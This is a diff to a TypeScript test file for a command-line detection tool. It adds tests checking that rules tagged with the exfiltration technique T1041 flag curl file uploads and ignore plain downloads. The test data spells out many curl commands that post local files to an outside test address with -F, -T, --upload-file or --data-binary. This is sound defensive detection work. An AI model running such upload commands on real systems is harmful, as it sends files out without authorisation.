@@ -9,7 +9,7 @@ import {
   TRADECRAFT_RULES,
   tradecraftSignal,
 } from "../../src/analysis/tradecraftRules.js";
-import { reconTechniques } from "../../src/analysis/reconTechniques.js";
+import { reconTechniques, webUploadPattern } from "../../src/analysis/reconTechniques.js";
 
 // Each case is a real (or representative) command line drawn from the DFIR Report corpus.
 const sig = (cmd: string, image = "") => tradecraftSignal(image, cmd);
@@ -788,7 +788,10 @@ describe("tradecraftRules — the converted rules match what the written ones ma
     const pairs = [
       ...TRADECRAFT_RULES.map((rule) => ({ written: rule.re, converted: onePassRegex(rule.re) })),
       { written: STRONG_CMD_WRITTEN, converted: STRONG_CMD },
-      { written: SUSP_CMD_WRITTEN, converted: SUSP_CMD },
+      {
+        written: { test: (t: string) => SUSP_CMD_WRITTEN.test(t) || webUploadPattern().test(t) },
+        converted: SUSP_CMD,
+      },
     ].filter(({ written, converted }) => converted !== written);
     expect(pairs.length).toBeGreaterThan(50);
 
@@ -853,5 +856,57 @@ describe("tradecraftRules — any command started through Start-Process (#4226)"
       "Start-Process cmdkey -Wait\nGet-ChildItem /list",
     ])
       expect(sig(cmd), cmd).toBeNull();
+  });
+});
+
+// #4282: the upload rule reads the short flags by their case, so `curl -f` is not `curl -F`.
+describe("web client upload flags (#4282)", () => {
+  const URL = "http://192.0.2.5/u";
+  const graders: [string, (cmd: string) => boolean][] = [
+    ["tradecraft table", (cmd) => tradecraftSignal("", cmd)?.mitre.includes("T1041") ?? false],
+    ["suspicious command", (cmd) => SUSP_CMD.test(cmd)],
+    ["ATT&CK tag", (cmd) => reconTechniques("", cmd).includes("T1041")],
+  ];
+
+  it.each([
+    `curl -F file=@x ${URL}`,
+    `curl -F "file=@x" ${URL}`,
+    `curl -F 'file=@x;type=text/plain' ${URL}`,
+    `curl -F"file=@x" ${URL}`,
+    `curl -Ffile=@x ${URL}`,
+    `curl -F \\"file=@x\\" ${URL}`,
+    `curl -F "$form" ${URL}`,
+    `curl -F "my file=@x" ${URL}`,
+    `curl -sF file=@x ${URL}`,
+    `curl -fsSF file=@x ${URL}`,
+    `CURL.EXE -F file=<x ${URL}`,
+    `curl --form file=@x ${URL}`,
+    `curl -T x ${URL}`,
+    `curl -T - ${URL}`,
+    `curl -sST "$f" ${URL}`,
+    `curl --upload-file x ${URL}`,
+    `curl --data-binary @x ${URL}`,
+    `curl -d @x ${URL}`,
+  ])("reports an upload: %s", (cmd) => {
+    for (const [name, grades] of graders) expect(grades(cmd), name).toBe(true);
+  });
+
+  it.each([
+    "curl -f http://localhost/health || exit 1",
+    `curl -f ${URL}`,
+    `curl -f "${URL}?a=b"`,
+    'curl -f "$URL"',
+    `curl -fsSL ${URL}`,
+    `curl -sf ${URL}`,
+    `curl -o x ${URL}`,
+    `curl -oFILE.tgz ${URL}`,
+    `curl -s ${URL} | grep -F ok`,
+    `curl ${URL} -OutFile x`,
+    `curl ${URL} -TimeoutSec 5`,
+    `wget -T 5 ${URL}`,
+    `wget -t 3 ${URL}`,
+    `wget -qO- ${URL}`,
+  ])("reports no upload: %s", (cmd) => {
+    for (const [name, grades] of graders) expect(grades(cmd), name).toBe(false);
   });
 });
